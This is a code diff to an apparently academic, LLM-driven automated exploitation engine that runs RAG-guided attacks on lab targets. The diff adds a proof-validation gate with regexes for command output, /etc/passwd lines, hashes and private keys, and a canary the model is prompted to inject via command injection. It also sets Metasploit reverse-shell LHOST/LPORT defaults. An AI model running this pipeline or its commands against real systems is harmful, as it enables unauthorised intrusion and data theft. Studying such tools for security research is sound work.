@@ -49,6 +49,125 @@ API_KEY_PATH = "/app/config/api_key.txt"
 os.makedirs(LOOT_DIR, exist_ok=True)
 
 
+# ---------------------------------------------------------------------------
+# PORTAO DE PROVA (TIER C manual) — rigor cientifico do "PWNED"
+# ---------------------------------------------------------------------------
+# PROBLEMA que isto corrige: no TIER C o proprio LLM declarava o success_check e
+# o motor so fazia `check in output`. Logo, substrings de pagina benigna (o campo
+# CSRF 'user_token' da pagina de LOGIN, o cabecalho 'Location:' de um 302, a
+# palavra 'Welcome') eram aceitas como invasao -> FALSOS POSITIVOS que inflam a
+# taxa de PWNED e contaminam a comparacao RAG vs baseline.
+#
+# Agora a confirmacao e DETERMINISTICA e independe do que o LLM "declara":
+#   CANARY  — o alvo refletiu um token aleatorio que so poderia sair via execucao
+#             no alvo (prova mais forte, inforjavel por pagina estatica).
+#   TOKEN   — JWT emitido pelo alvo, payload decodificado (via _extract_proof).
+#   STRONG  — sinal deterministico de execucao/vazamento na resposta (uid=, linha
+#             do /etc/passwd, hash de senha, chave privada, prompt de shell...).
+#   MEDIUM  — success_check presente, NAO-boilerplate e especifico (zona cinza:
+#             conta como acesso, mas a forca fica registrada p/ filtrar no artigo).
+#   WEAK    — success_check e boilerplate de pagina benigna -> REJEITADO (nao PWNED).
+#   NONE    — success_check ausente da resposta -> sem prova.
+
+# Substrings que, isoladas, NUNCA provam exploracao (aparecem em paginas normais).
+_WEAK_CHECKS = {
+    "user_token", "location:", "location", "welcome", "login", "logout", "home",
+    "dashboard", "html", "<html", "<!doctype", "doctype", "<head", "<body",
+    "<title", "</html>", "</body>", "200 ok", "302 found", "301 moved",
+    "set-cookie", "phpsessid", "jsessionid", "content-type", "content-length",
+    "server:", "date:", "connection:", "x-powered-by", "<form", "<input",
+    "<div", "<meta", "<script", "favicon", "href", "dvwa", "success", "true",
+    "false", "ok", "admin", "user", "username", "password", "session", "cookie",
+    "token", "csrf", "authentication", "auth", "200", "302", "301", "403",
+    "401", "404", "error", "page",
+}
+
+# Sinais DETERMINISTICOS de execucao de codigo / vazamento no alvo (independem do
+# success_check declarado pelo LLM). Casar qualquer um => STRONG.
+_STRONG_PROOF_RE = [
+    r"uid=\d+\([^)]*\)\s+gid=\d+",          # saida real de `id`: uid=0(root) gid=0(root)
+    r"\buid=\d+\(",
+    r"^root:.*:0:0:",                        # linha root do /etc/passwd
+    r":[0-9]+:[0-9]+:[^:]*:/[^:]*:/(bin|usr)/", # qualquer linha de /etc/passwd
+    r"\bmeterpreter\b",
+    r"nt authority\\system",
+    r"microsoft windows \[version",
+    r"\$2[aby]\$\d\d\$[./A-Za-z0-9]{53}",    # bcrypt
+    r"\$6\$[./A-Za-z0-9]{8,}",               # sha512-crypt
+    r"\$1\$[./A-Za-z0-9]{8,}",               # md5-crypt
+    r"-----BEGIN (?:RSA |OPENSSH |EC |DSA )?PRIVATE KEY-----",
+    r"\b[0-9a-f]{32}\b[^0-9a-f].*\b[0-9a-f]{32}\b",  # >=2 hashes md5-like (dump)
+]
+_STRONG_PROOF_RE = [re.compile(rx, re.I | re.M) for rx in _STRONG_PROOF_RE]
+
+
+def _is_weak_check(check):
+    """True se o success_check for boilerplate de pagina benigna (nao e prova)."""
+    c = (check or "").strip().lower()
+    if len(c) < 4:
+        return True
+    if c in _WEAK_CHECKS:
+        return True
+    if re.fullmatch(r"</?[a-z][a-z0-9]*\s*/?>?", c):       # tag HTML solta
+        return True
+    if re.fullmatch(r"[a-z][a-z0-9-]*:", c):               # nome de header HTTP
+        return True
+    if re.fullmatch(r"http/\d(?:\.\d)?.*|\d{3}", c):       # status/codigo HTTP
+        return True
+    return False
+
+
+def _strip_command_echo(output, cmd):
+    """Remove da saida as linhas que sao apenas uma REPRODUCAO do comando enviado
+    (eco de shell com 'set -x', prompts '$ '/'+ ', e sobretudo tracebacks que
+    reimprimem o codigo-fonte). Sem isto, um canary/substring embutido NO PROPRIO
+    comando casa consigo mesmo quando o comando falha e e ecoado de volta — um
+    falso positivo (ex.: SyntaxError de um python3 -c que nunca executou). A prova
+    so vale no que resta: a resposta REAL do alvo, que nao e trecho do comando."""
+    norm_cmd = re.sub(r"\s+", " ", cmd or "").strip()
+    if not norm_cmd:
+        return output or ""
+    kept = []
+    for line in (output or "").splitlines():
+        s = re.sub(r"\s+", " ", line).strip()
+        s = re.sub(r"^[+$>\s]+", "", s)        # tira prefixo de trace/prompt do shell
+        # Remove so a REPRODUCAO SUBSTANCIAL do comando (>=30 chars), p/ matar o
+        # eco de um comando que falhou e foi reimpresso (traceback/set -x). NAO
+        # remove um token curto (ex.: o proprio canary 'RAGSPLOIT_xxxx' numa linha
+        # isolada) que o ALVO ecoou de volta via command-injection — esse e prova
+        # legitima, mesmo que o canary tambem apareca dentro do payload do comando.
+        if len(s) >= 30 and (s in norm_cmd or norm_cmd in s):
+            continue
+        kept.append(line)
+    return "\n".join(kept)
+
+
+def classify_manual_proof(check, output, canary=""):
+    """Classifica a FORCA da prova de uma rodada do TIER C, de forma deterministica.
+    Retorna (verified: bool, strength: str, reason: str). Ver tabela acima.
+    OBS: 'output' deve vir JA sem o eco do comando (use _strip_command_echo antes),
+    senao um canary/substring embutido no proprio comando casa consigo mesmo."""
+    out = output or ""
+    if canary and canary.lower() in out.lower():
+        return True, "CANARY", ("canary '%s' refletido pelo alvo: execucao de "
+                                "codigo NO ALVO confirmada" % canary)
+    for rx in _STRONG_PROOF_RE:
+        m = rx.search(out)
+        if m:
+            return True, "STRONG", ("sinal deterministico de execucao/vazamento na "
+                                    "resposta: '%s'" % m.group(0)[:60])
+    check = (check or "").strip()
+    if not check:
+        return False, "NONE", "nenhum success_check declarado"
+    if check not in out:
+        return False, "NONE", "success_check '%s' ausente na resposta" % check
+    if _is_weak_check(check):
+        return False, "WEAK", ("success_check '%s' e boilerplate de pagina benigna "
+                               "(presente mesmo SEM exploracao): nao e prova" % check)
+    return True, "MEDIUM", ("success_check '%s' presente, nao-boilerplate e especifico"
+                            % check)
+
+
 class AttackEngine(PipelineBase):
     def __init__(self, attacker_ip, use_rag=True, allow_brute=True,
                  resume=False, explain=False, objective="foothold",
@@ -255,7 +374,8 @@ class AttackEngine(PipelineBase):
         resumo = ", ".join("%s=%s" % (k, v) for k, v in campos.items()) or "(payload sem campos de identidade)"
         return "JWT emitido pelo servidor; payload decodificado (base64url) -> " + resumo
 
-    def save_evidence_file(self, port, request, success_check, response, proof=""):
+    def save_evidence_file(self, port, request, success_check, response, proof="",
+                           strength="", reason=""):
         """Salva um artefato de EVIDENCIA por foothold: requisicao enviada +
         resposta crua do servidor + prova decodificada. Entregavel p/ a banca."""
         now = datetime.datetime.now()
@@ -266,6 +386,11 @@ class AttackEngine(PipelineBase):
             "=" * 60, "EVIDENCIA DE EXPLORACAO MANUAL (TIER C)", "=" * 60,
             "DATA: %s" % now, "ALVO: %s:%s" % (self.target_ip, port),
             "MOTOR: MANUAL (TIER C / guiado por RAG) - sem modulo Metasploit",
+        ]
+        if strength:
+            blk += ["FORCA DA PROVA: %s%s" % (strength,
+                    (" (%s)" % reason) if reason else "")]
+        blk += [
             "-" * 60, "REQUISICAO ENVIADA (comando executado no atacante):", request,
             "-" * 60, "PROVA (substring exigida presente na resposta): '%s'" % success_check,
             "-" * 60, "RESPOSTA CRUA DO SERVIDOR:", (response or "")[:4000],
@@ -493,6 +618,9 @@ class AttackEngine(PipelineBase):
                 attacker=getattr(self, "attacker_ip", None),
                 rag_enabled=getattr(self, "use_rag", True),
                 kb_snapshot=getattr(self, "kb_snapshot", None),
+                # Sessao MSF e prova direta; foothold manual carrega a forca do portao.
+                proof_strength=("MSF_SESSION" if self.session_id
+                                else (self.manual_access or {}).get("proof_strength")),
             )
         except Exception:
             pass
@@ -647,6 +775,41 @@ class AttackEngine(PipelineBase):
             text = text[:1800] + "\n...(truncado)"
         return text
 
+    def custom_cards_for_port(self, port):
+        """Devolve o texto dos custom cards do usuario JA PROVISIONADOS cuja porta
+        casa com esta, para garantir que essa intel autoritativa chegue a decisao
+        (a busca semantica pura perdia 1 vetor entre ~940). So atua com RAG ligado;
+        sem card provisionado p/ a porta, devolve "" (no-op). Nao injeta resposta:
+        e conteudo que o proprio usuario colocou no KB."""
+        if not self.use_rag:
+            return ""
+        try:
+            from src import custom_cards as _cc
+        except Exception:
+            return ""
+        try:
+            cards = _cc.list_cards()
+        except Exception:
+            return ""
+        blocks = []
+        for c in cards:
+            if not c.get("provisioned"):
+                continue
+            try:
+                if str(c.get("port")) != str(port):
+                    continue
+            except Exception:
+                continue
+            try:
+                blocks.append(_cc.build_text(c))
+            except Exception:
+                pass
+        if not blocks:
+            return ""
+        return ("--- CUSTOM SCENARIO INTEL FOR THIS PORT (user-provisioned, "
+                "AUTHORITATIVE - prefer this exact module/options) ---\n\n"
+                + "\n\n".join(blocks))
+
     def web_app_cards(self, web_context):
         """Para cada app/path descoberto na enum web, faz uma query FOCADA no RAG
         e junta os cards-receita especificos, garantindo que cheguem ao prompt
@@ -736,6 +899,14 @@ class AttackEngine(PipelineBase):
         except Exception:
             workdir = "/tmp"
         history = []
+        # Canary inforjavel: um token aleatorio que SO pode aparecer na resposta se
+        # o atacante conseguir fazer o ALVO emiti-lo (echo via RCE, arquivo escrito
+        # e lido de volta pelo app...). Pagina estatica benigna nunca o contem, o
+        # que elimina os falsos positivos de "PWNED por boilerplate".
+        import secrets as _secrets
+        canary = "RAGSPLOIT_%s" % _secrets.token_hex(6)
+        transcript = []   # registro por rodada (cmd + saida + veredito da prova),
+                          # salvo SEMPRE (inclusive na falha) p/ diagnosticar o TIER C.
         print(f"\n{C_MAGENTA}>>> [FASE 3] EXPLORACAO (MANUAL / TIER C){C_RESET}")
         for rnd in range(1, max_rounds + 1):
             hist_txt = "\n".join(f"$ {c}\n{o[:600]}" for c, o in history[-4:]) \
@@ -778,10 +949,25 @@ via the Exploit-DB corpus, not via hand-written recipes):
 COMMANDS ALREADY RUN AND THEIR OUTPUT:
 {hist_txt}
 
+PROOF — HOW THIS RUN IS SCORED (read carefully, this is enforced deterministically):
+A run only counts as PWNED if the TARGET itself produces proof of exploitation.
+Benign-page boilerplate is REJECTED automatically and does NOT count, so never use
+as success_check: 'user_token', 'Welcome', 'Location:', 'login', a page <title>,
+an HTML tag, an HTTP status/header, a session-cookie name, or the bare words
+'token'/'admin'/'success'. Those appear on normal pages WITHOUT any exploit.
+STRONGEST PROOF = THE CANARY: make the TARGET emit this exact string back to you:
+  CANARY = {canary}
+e.g. command injection `;echo {canary}`, or write it to a file via the app then
+read the file back through the app, or have a PoC print it. If the canary appears
+in the response, exploitation on the target is proven beyond doubt. PREFER THIS.
+Otherwise valid proof is dumped protected data that a benign page never returns:
+`uid=` from `id`, a /etc/passwd line, password hashes, a decoded auth-token VALUE
+(not the word "token"), another user's private record.
+
 Return JSON ONLY:
 {{
   "commands": ["shell command 1", "shell command 2"],
-  "success_check": "substring proving code execution ON THE TARGET (e.g. uid=)",
+  "success_check": "the EXACT proof substring to look for in the response (prefer the canary {canary}; else dumped data like uid= or a /etc/passwd line). NEVER page boilerplate.",
   "done": false,
   "reason": "what you are trying and why"
 }}
@@ -792,8 +978,9 @@ PAYLOAD / SHELL-QUOTING RULES (the #1 cause of failed web PoCs - follow exactly)
   the quote). For HTTP that sends JSON, STRONGLY PREFER python3 over curl: build
   a dict and json.dumps it (Python does all the escaping), and wrap the whole
   python3 -c "..." in shell DOUBLE quotes. This sidesteps every quoting trap.
-- success_check must be PROOF in the HTTP response: an auth token field (e.g.
-  "token" or "authentication") or dumped protected data - NOT uid= for web logic.
+- success_check must be PROOF in the HTTP response: the canary {canary} (best),
+  or dumped protected data. A field NAME like "token"/"authentication" is NOT
+  proof (it exists on benign pages) - use the decoded VALUE or the canary instead.
 
 If the output above already proves execution on the target, set done=true.
 """
@@ -824,27 +1011,94 @@ If the output above already proves execution on the target, set done=true.
                 output = output[:4000]
                 print(f"{C_CYAN}{output}{C_RESET}")
                 history.append((cmd, output))
-                if check and check in output:
-                    print(f"{C_GREEN}[***] SUCESSO MANUAL! '{check}' presente na saida.{C_RESET}")
-                    proof = self._extract_proof(output)
+
+                # PORTAO DE PROVA deterministico: nao basta `check in output` — o
+                # criterio frouxo (escolhido pelo LLM) era a fonte dos falsos
+                # positivos. So conta como PWNED se a prova for CANARY/TOKEN/STRONG,
+                # ou um success_check presente, especifico e NAO-boilerplate (MEDIUM).
+                # A prova e avaliada sobre a saida SEM o eco do comando: um canary/
+                # substring embutido no proprio comando casa consigo mesmo quando o
+                # comando falha e e reimpresso (ex.: SyntaxError de python3 -c). A
+                # saida CRUA segue salva na evidencia para forense.
+                clean_out = _strip_command_echo(output, cmd)
+                verified, strength, reason = classify_manual_proof(check, clean_out, canary)
+                jwt_proof = self._extract_proof(clean_out)
+                if not verified and jwt_proof:
+                    verified, strength, reason = True, "TOKEN", jwt_proof
+                transcript.append({"round": rnd, "command": cmd, "success_check": check,
+                                   "output": output[:800], "verified": verified,
+                                   "strength": strength, "reason": reason})
+
+                if verified:
+                    proof = jwt_proof or self._extract_proof(clean_out)
+                    print(f"{C_GREEN}[***] SUCESSO MANUAL [{strength}] — {reason}{C_RESET}")
                     self.manual_access = {"port": port, "command": cmd,
                                           "output": output, "success_check": check,
-                                          "proof": proof}
+                                          "proof": proof, "proof_strength": strength,
+                                          "proof_reason": reason, "canary": canary}
                     self.evidence["manual_shell"] = output
                     self.evidence["manual_proof"] = {"port": port, "request": cmd,
                                                      "success_check": check,
-                                                     "response": output, "proof": proof}
-                    self.history.append(f"[SUCESSO MANUAL] Porta {port}: {cmd}")
+                                                     "response": output, "proof": proof,
+                                                     "proof_strength": strength,
+                                                     "proof_reason": reason}
+                    self.history.append(f"[SUCESSO MANUAL/{strength}] Porta {port}: {cmd}")
                     if proof:
                         print(f"{C_GREEN}[PROVA] {proof}{C_RESET}")
                     try:
-                        self.save_evidence_file(port, cmd, check, output, proof)
+                        self.save_evidence_file(port, cmd, check, output, proof,
+                                                strength=strength, reason=reason)
                     except Exception as _e:
                         print(f"{C_RED}[EVIDENCIA] nao salvou arquivo: {_e}{C_RESET}")
+                    self._save_manual_transcript(port, transcript, canary,
+                                                 outcome="PWNED (%s)" % strength)
                     return True
+
+                # Houve um match frouxo? Rejeita, explica e realimenta o LLM para
+                # que a proxima rodada busque prova REAL (idealmente o canary).
+                if check and check in output:
+                    print(f"{C_YELLOW}[MANUAL] REJEITADO [{strength}]: {reason}. "
+                          f"Nao conta como invasao.{C_RESET}")
+                    history.append(("(proof rejected)",
+                        "Your success_check '%s' was REJECTED as benign boilerplate "
+                        "(%s). It is NOT proof of exploitation. Get the TARGET to emit "
+                        "the canary %s, or dump protected data (uid=, /etc/passwd, "
+                        "hashes), and set success_check to THAT." % (check, strength, canary)))
         print(f"{C_RED}[MANUAL] Esgotadas as rodadas sem confirmar execucao.{C_RESET}")
+        self._save_manual_transcript(port, transcript, canary,
+                                     outcome="FALHA (sem prova de execucao)")
         return False
 
+    def _save_manual_transcript(self, port, transcript, canary, outcome=""):
+        """Grava o transcript do TIER C (comando + saida + veredito da prova por
+        rodada), SEMPRE — inclusive na falha. Sem isto, quando o TIER C nao obtem
+        acesso nao sobra registro do que foi tentado (o evidence_ so e escrito no
+        sucesso), impossibilitando diagnosticar POR QUE falhou."""
+        try:
+            now = datetime.datetime.now()
+            safe_ip = self.target_ip.replace(".", "_")
+            fn = "manual_tier_c_%s_%s_%s.txt" % (safe_ip, port, now.strftime("%Y-%m-%d_%H-%M-%S"))
+            fp = os.path.join(LOOT_DIR, fn)
+            L = ["=" * 60, "TRANSCRIPT TIER C (exploracao manual guiada por RAG)", "=" * 60,
+                 "DATA: %s" % now, "ALVO: %s:%s" % (self.target_ip, port),
+                 "CANARY desta sessao: %s" % canary, "RESULTADO: %s" % outcome,
+                 "RODADAS executadas: %d" % len(transcript), "=" * 60]
+            if not transcript:
+                L.append("(nenhum comando chegou a ser executado)")
+            for t in transcript:
+                L += ["-" * 60,
+                      "[rodada %s] veredito=%s (%s)" % (t["round"],
+                           "ACEITO:" + t["strength"] if t["verified"] else "REJEITADO:" + t["strength"],
+                           t["reason"]),
+                      "success_check declarado: %r" % t["success_check"],
+                      "COMANDO:", t["command"],
+                      "SAIDA (ate 800 chars):", t["output"]]
+            L.append("=" * 60)
+            with open(fp, "w", encoding="utf-8") as f:
+                f.write("\n".join(L))
+            print(f"{C_CYAN}[TIER C] transcript salvo: {fp}{C_RESET}")
+        except Exception as e:
+            print(f"{C_RED}[TIER C] nao salvou transcript: {e}{C_RESET}")
 
     def map_cves(self, port, banner, rag_context="", web_context=""):
         """MODO 2a (coverage_map): mapeia, SEM explorar, as CVEs/vulnerabilidades
@@ -1017,24 +1271,37 @@ Return JSON ONLY:
                                  f"which metasploit module, exact options, TARGETURI and "
                                  f"payload. {web_sig}")
                         _seen = set()
+                        # Pool mais largo (k=10 por query) p/ que cards autoritativos
+                        # (red_team_intel / custom cards, 1 vetor cada entre ~940) entrem
+                        # no conjunto; o re-rank abaixo os flutua acima dos distratores.
                         for _q in (q_web, q_msf):
                             try:
-                                for _d in self.rag.query(_q, k=5):
+                                for _d in self.rag.query(_q, k=10):
                                     _k = _d.page_content[:120]
                                     if _k not in _seen:
                                         _seen.add(_k); docs.append(_d)
                             except Exception:
                                 pass
-                        docs = docs[:8]
+                        # Re-rank por TYPE/RANK/plataforma (mesmo criterio do benchmark):
+                        # antes o pipeline real usava so similaridade pura e o peso
+                        # red_team_intel=6.0 nunca era aplicado aqui (bug de recuperacao).
+                        docs = self.rag.rerank_docs(docs, banner=banner, k=8)
                     else:
                         query = (f"attack recipe for port {port} service banner {banner}: "
                                  f"which metasploit module, exact options and payload to use. {web_sig}")
-                        docs = self.rag.query(query, k=8)
+                        docs = self.rag.query_reranked(query, k=8, pool=20, banner=banner)
                     if docs: rag_context = "\n\n".join([d.page_content for d in docs[:8]])
                     if self._is_web(port, banner):
                         _wac = self.web_app_cards(web_context)
                         if _wac:
                             rag_context = _wac + "\n\n" + rag_context
+                    # Custom cards do usuario JA PROVISIONADOS p/ esta porta: intel
+                    # autoritativa (1 vetor entre ~940) que a similaridade pura perdia.
+                    # Surfacing deterministico no braco RAG, igual a intel forjada do
+                    # benchmark; so no-op se nao houver card provisionado p/ a porta.
+                    _ccards = self.custom_cards_for_port(port)
+                    if _ccards:
+                        rag_context = _ccards + "\n\n" + rag_context
                     print(f"\n{C_MAGENTA}=== [RAG DEBUG] MEMORIA RECUPERADA ==={C_RESET}")
                     print(f"{C_MAGENTA}{rag_context}{C_RESET}")
                     print(f"{C_MAGENTA}======================================{C_RESET}\n")
@@ -1284,8 +1551,20 @@ Return JSON ONLY:
             m_name = clean_name
 
             opts = {"RHOSTS": self.target_ip, "RPORT": int(port)}
-            opts.update(llm_options) 
-            
+            opts.update(llm_options)
+
+            # LHOST/LPORT DETERMINISTICOS p/ exploit: payloads reverse (default de
+            # muitos modulos, incl. php/meterpreter_reverse_tcp) EXIGEM LHOST, e
+            # varios exploits que servem um stager por HTTP montam a URL com LHOST
+            # (ex.: http://<LHOST>:<SRVPORT>/payload.php). O LLM nem sempre injeta
+            # esse IP de infra e o card pode nao traze-lo -> sem LHOST o alvo nao
+            # busca o payload e NENHUMA sessao e criada (o modulo "falha" sem erro
+            # obvio). Fixamos o IP do atacante, que o pipeline conhece. SRVHOST, se
+            # ausente, tambem aponta p/ o atacante (senao faz bind em 0.0.0.0, ok).
+            if strategy == "exploit_cve":
+                opts.setdefault("LHOST", self.attacker_ip)
+                opts.setdefault("LPORT", 4444)
+
             if strategy in ("exploit_cve", "enumeration"):
                 self._inject_creds(m_type, m_name, opts, port)
             if strategy != "skip":
